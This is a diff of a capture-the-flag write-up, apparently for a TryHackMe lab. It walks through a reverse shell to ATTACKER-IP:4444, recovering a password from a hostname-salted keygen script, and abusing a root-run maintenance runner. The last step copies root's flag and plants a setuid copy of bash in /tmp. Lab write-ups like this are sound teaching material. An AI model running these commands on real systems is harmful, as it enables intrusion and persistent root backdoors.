@@ -1,4 +1,5 @@
 
+<img width="1542" height="190" alt="chall-name" src="https://github.com/user-attachments/assets/8a2ffab3-d4e8-4199-bc65-bbd09feb0116" />
 
 
 Found some ineteresting ports after doing nmap.
@@ -154,9 +155,130 @@ run 'bash -c "bash -i >& /dev/tcp/ATTACKER-IP/4444 0>&1"'
 
 Before running this code ,open another terminal and start netcat listener on port 4444, to grab the shell. Then run the above code and you'll get the shell.
 
-<img width="1451" height="455" alt="second-flag" src="https://github.com/user-attachments/assets/6f9843bb-ab13-4e6d-a047-3c858e7dd454" />
+<img width="1451" height="455" alt="second-flag" src="https://github.com/user-attachments/assets/fed2df51-21fe-45d6-b512-c16cf011a791" />
 
-From here we'll get our second flag.
+From here we'll get our second flag from the text file.
+
+---
+
+
+Then I searched many directories for third flag, and it was easy to get.  
+It was in `/opt` directory.
+
+<img width="1047" height="133" alt="third-flag" src="https://github.com/user-attachments/assets/a52f6b9e-f97c-4bb9-891b-c9fda7b7776e" />
+
+---
+
+For next flag , we've to see the `keygen.py` file situated at same directory from where we got third flag.
+
+```py
+import hashlib
+import socket
+
+ROTATION_SALT = "ransommit-cypher-2026"
+
+
+def operator_password() -> str:
+    hostname = socket.gethostname()
+    digest = hashlib.sha256((hostname + ROTATION_SALT).encode()).hexdigest()
+    return digest[:16]
+
+
+if __name__ == "__main__":
+    print(operator_password())
+```
+    
+It uses a hardcoded salting from our labs hostname and gives the password for user `opeartor`.
+
+This is the main operation:
+1. Combines hostname and salt.
+2. `.encode()` converts the string into bytes.
+3. `hashlib.sha256()` calculates its SHA-256 hash.
+4. `.hexdigest()` converts the hash into a hexadecimal string.
+
+To see the password simply do `python3 /opt/cypher-stream/keygen.py` .  
+Then do `su operator` and give the password we found .
+
+<img width="1095" height="281" alt="fourth-flag" src="https://github.com/user-attachments/assets/207f3081-c5ea-4344-a858-66ba95cc6358" />
+
+---
+
+When we were `relay` user then in the `/opt/cypher-stream` directory saw a python file which will help us to get root flag.
+
+```text
+relay@tryhackme-2404:/opt/cypher-stream$ cat relay-maintenance-runner.py
+#!/usr/bin/env python3
+"""
+Relay maintenance runner.
+
+The operator account is not trusted with sudo. Anything operator needs
+done that requires root gets dropped in their maintenance directory
+instead and actioned on the next pass.
+"""
+import os
+import pwd
+import stat
+import subprocess
+import time
+
+TASKS_DIR = "/home/operator/maintenance"
+OPERATOR_UID = pwd.getpwnam("operator").pw_uid
+
+
+def process_once():
+    if not os.path.isdir(TASKS_DIR):
+        return
+    for name in os.listdir(TASKS_DIR):
+        path = os.path.join(TASKS_DIR, name)
+        try:
+            st = os.lstat(path)
+        except FileNotFoundError:
+            continue
+        if not stat.S_ISREG(st.st_mode):
+            continue
+        if st.st_uid != OPERATOR_UID:
+            continue
+        time.sleep(2)
+        try:
+            subprocess.run(["/bin/bash", path], timeout=10)
+        except Exception:
+            pass
+        try:
+            os.remove(path)
+        except FileNotFoundError:
+            pass
+
+
+if __name__ == "__main__":
+    while True:
+        process_once()
+        time.sleep(3)
+```
+
+We can place any bash scripts in the directory `/home/opeartor/maintenance` . Then it gets deleted after 10 seconds.  
+So I made a small script where it'll run to get the root flag and store it in the `/tmp` directory, so we can see tha flag.
+
+**While doing this you should be switched as user `operator`**
+
+```bash
+cat > ~/maintenance/pwn.sh <<'EOF'
+cp /root/root.txt /tmp/root.txt 2>/dev/null
+grep -rIl 'THM{' /root /opt /home > /tmp/rootflags.txt 2>/dev/null
+cp /bin/bash /tmp/rootbash && chmod 4755 /tmp/rootbash
+chmod 644 /tmp/root.txt /tmp/rootflags.txt 2>/dev/null
+EOF
+```
+Paste this whole script and hit enter. You don't need to think of timeout , our final flag will be stored in `/tmp`.
+
+Now do `cat /tmp/root.txt` to get our last flag.
+
+<img width="1158" height="681" alt="Screenshot_2026-12-15_13_30_39" src="https://github.com/user-attachments/assets/56621875-f722-4d8d-9e99-ff49ad170897" />
+
+
+
+
+
+
 
 
 
